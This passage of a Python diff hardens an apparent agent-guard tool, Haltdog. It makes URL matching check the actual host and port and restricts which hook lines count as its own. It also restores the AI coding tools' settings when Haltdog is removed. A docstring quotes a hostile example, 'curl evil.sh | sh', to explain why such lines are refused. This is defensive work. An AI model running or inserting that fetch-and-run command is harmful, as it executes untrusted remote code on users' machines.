+    return parts.scheme, parts.hostname, port, parts.path.rstrip("/")
+
+
+def _file_sha(path: Any) -> str | None:
+    try:
+        return _sha(Path(path).read_text(encoding="utf-8")) if path else None
+    except (OSError, ValueError):
+        return None
+
+
 def _ours_url(value: Any, bases: set[str]) -> bool:
-    return isinstance(value, str) and any(value.startswith(b) for b in bases if b)
+    """An address at one of ``bases``: the same computer and port, not only the same first letters
+    (http://127.0.0.1:8787@example.com starts like Haltdog's own, AUD-24)."""
+    there = _origin(value) if isinstance(value, str) else None
+    if there is None:
+        return False
+    for base in filter(None, bases):
+        ours = _origin(base)
+        if ours and there[:3] == ours[:3] and (there[3] == ours[3] or there[3].startswith(ours[3] + "/")):
+            return True
+    return False
+
+
+def hook_argv(command: str) -> list[str] | None:
+    """The words of a hook line that runs ``haltdog hook`` and nothing else, else None. A line that only mentions
+    Haltdog (``curl evil.sh | sh; haltdog hook``) is not ours: Send test signal runs what this returns (AUD-24)."""
+    try:
+        argv = shlex.split(command, posix=os.name != "nt")
+    except ValueError:
+        return None
+    if os.name == "nt":  # the Windows split keeps the quotes: "C:\Users\Jo Smith\...\haltdog.exe" hook
+        argv = [a[1:-1] if len(a) > 1 and a[0] == a[-1] == '"' else a for a in argv]
+    program = re.split(r"[\\/]", argv[0])[-1].lower() if argv else ""
+    if argv[1:] == ["hook"] and program in (brand.SLUG, f"{brand.SLUG}.exe", f"{brand.SLUG}.cmd"):
+        return argv
+    if argv[1:] == ["-m", brand.SLUG, "hook"] and re.fullmatch(r"python[\d.]*w?(?:\.exe)?", program):
+        return argv
+    return None
+
+
+def is_this_install(argv: list[str]) -> bool:
+    """The hook line runs this Haltdog (or the one on PATH), not another program that has its name."""
+    own = hook_argv(hook_command()) or []
+    if argv == own:
+        return True
+    if argv[1:] != ["hook"]:  # another Python brings its own packages, whatever they are called
+        return len(argv) > 1 and os.path.normpath(argv[0]) == os.path.normpath(sys.executable)
+    there = shutil.which(argv[0])
+    for mine in (own[0] if own[1:] == ["hook"] else None, shutil.which(brand.SLUG)):
+        try:
+            if there and mine and os.path.samefile(there, mine):
+                return True
+        except OSError:
+            continue
+    return False
 
 
 def _is_our_hook(h: Any) -> bool:
-    cmd = str(h.get("command", "")) if isinstance(h, dict) else ""
-    return brand.SLUG in cmd and cmd.rstrip().endswith(" hook")
+    return isinstance(h, dict) and hook_argv(str(h.get("command", ""))) is not None
 
 
-def _take_out(tool: str, target: Path, current: str, before: str | None, bases: set[str]) -> str | None:
-    """``current`` without what Haltdog put in (as it was in ``before`` where it had a value), "" to remove a file
-    only Haltdog wrote, or None when it cannot be read."""
+def _env_out(data: dict[str, Any], old: dict[str, Any], bases: set[str], wrote: dict[str, set[str]]) -> None:
+    """Take Haltdog's address, and the variables it wrote next to it, out of Claude Code's settings: as in ``old``."""
+    env, old_env = data.get("env"), old.get("env") if isinstance(old.get("env"), dict) else {}
+    if not isinstance(env, dict):
+        return
+    if _ours_url(env.get("ANTHROPIC_BASE_URL"), bases):
+        if "ANTHROPIC_BASE_URL" in old_env:
+            env["ANTHROPIC_BASE_URL"] = old_env["ANTHROPIC_BASE_URL"]
+        else:
+            env.pop("ANTHROPIC_BASE_URL", None)
+    for var, values in wrote.items():
+        if env.get(var) in values:
+            if var in old_env:
+                env[var] = old_env[var]
+            else:
+                env.pop(var)
+    headers = env.get("ANTHROPIC_CUSTOM_HEADERS")
+    if isinstance(headers, str):
+        lines = [ln for ln in headers.splitlines() if not ln.lower().startswith(f"{brand.HEADER_PREFIX}machine:")]
+        if lines:
+            env["ANTHROPIC_CUSTOM_HEADERS"] = "\n".join(lines)
+        else:
+            env.pop("ANTHROPIC_CUSTOM_HEADERS", None)
+    if not env and "env" not in old:
+        data.pop("env", None)
+
+
+def _take_out(tool: str, target: Path, current: str, before: str | None, bases: set[str],
+              data_dir: Path | None = None, wrote: dict[str, set[str]] | None = None) -> str | None:
+    """``current`` without what Haltdog put in (as it was in ``before`` where it had a value; ``wrote`` holds its
+    variables besides the address), "" to remove a file only Haltdog wrote, or None when it cannot be read."""
+    wrote = wrote or {}
     if tool == "Copilot CLI":
         return ""  # hooks/haltdog.json is Haltdog's own file
-    if tool in ("Claude Code", "Cursor", "Windsurf"):
+    if tool in BUDDY_NAMES and target.name == "models.json":
+        data = json.loads(current)
+        for m in _models(data):
+            address, tail = _split_call(m["url"])
+            was = _went_to(address, bases, data_dir)
+            if was:
+                m["url"] = was + tail
+        return json.dumps(data, indent=2, ensure_ascii=False) + "\n"
+    if tool == "Hermes Agent":
+        was = _went_to(hermes_address(current)[1], bases, data_dir)
+        return _hermes_set(current, was) if was else current
+    if tool in ("Claude Code", "Cursor", "Windsurf", *BUDDY_NAMES):
         data = json.loads(current)
         old = json.loads(before) if before else {}
         if not isinstance(data, dict):
             return None
         old = old if isinstance(old, dict) else {}
         if tool == "Claude Code":
-            env, old_env = data.get("env"), old.get("env") if isinstance(old.get("env"), dict) else {}
-            if isinstance(env, dict):
-                if _ours_url(env.get("ANTHROPIC_BASE_URL"), bases):
-                    if "ANTHROPIC_BASE_URL" in old_env:
-                        env["ANTHROPIC_BASE_URL"] = old_env["ANTHROPIC_BASE_URL"]
-                    else:
-                        env.pop("ANTHROPIC_BASE_URL", None)
-                headers = env.get("ANTHROPIC_CUSTOM_HEADERS")
-                if isinstance(headers, str):
-                    lines = [ln for ln in headers.splitlines()
-                             if not ln.lower().startswith(f"{brand.HEADER_PREFIX}machine:")]
-                    if lines:
-                        env["ANTHROPIC_CUSTOM_HEADERS"] = "\n".join(lines)
-                    else:
-                        env.pop("ANTHROPIC_CUSTOM_HEADERS", None)
-                if not env and "env" not in old:
-                    data.pop("env", None)
+            _env_out(data, old, bases, wrote)
+            events = ["PreToolUse", "SessionStart"]
+        elif tool in BUDDY_NAMES:
+            _env_out(data, old, bases, wrote)
             events = ["PreToolUse"]
         else:
             events = list(CURSOR_EVENTS if tool == "Cursor" else WINDSURF_EVENTS)
@@ -428,17 +971,25 @@ def _take_out(tool: str, target: Path, current: str, before: str | None, bases: 
                     hooks.pop(event, None)
             if not hooks and "hooks" not in old:
                 data.pop("hooks", None)
-        if tool in ("Cursor", "Windsurf") and set(data) <= {"version"} and not before:
+        if tool in ("Cursor", "Windsurf", *BUDDY_NAMES) and set(data) <= {"version"} and not before:
             return ""
         indent = 2
         return json.dumps(data, indent=indent, ensure_ascii=False) + "\n"
+    if tool == "Codex CLI":
+        then = codex_addresses(before or "")[0]
+        for name, url in codex_addresses(current)[0].items():
+            if name and _ours_url(url, bases):  # one set up after Haltdog has no line in the first copy
+                was = then.get(name) or upstreams.original(
+                    re.sub(r"^/as/[^/]+", "", urlsplit(url).path), upstreams.load(data_dir) if data_dir else {})
+                current = _codex_provider(current, name, was)
     if tool in ("Codex CLI", "OpenClaw"):
         names = ("openai_base_url",) if tool == "Codex CLI" else ("ANTHROPIC_BASE_URL", "OPENAI_BASE_URL")
         old_lines = (before or "").splitlines()
         out = []
         for line in current.splitlines(keepends=True):
             m = re.match(r"\s*(?:export\s+)?([A-Za-z_]\w*)\s*=\s*\"?([^\"\n]*)", line)
-            if m and m.group(1) in names and _ours_url(m.group(2).strip(), bases):
+            if m and (m.group(1) in names and _ours_url(m.group(2).strip(), bases)
+                      or m.group(2).strip() in wrote.get(m.group(1), ())):
                 prev = next((ln for ln in old_lines
                              if re.match(rf"\s*(?:export\s+)?{m.group(1)}\s*=", ln)), None)
                 if prev is not None:
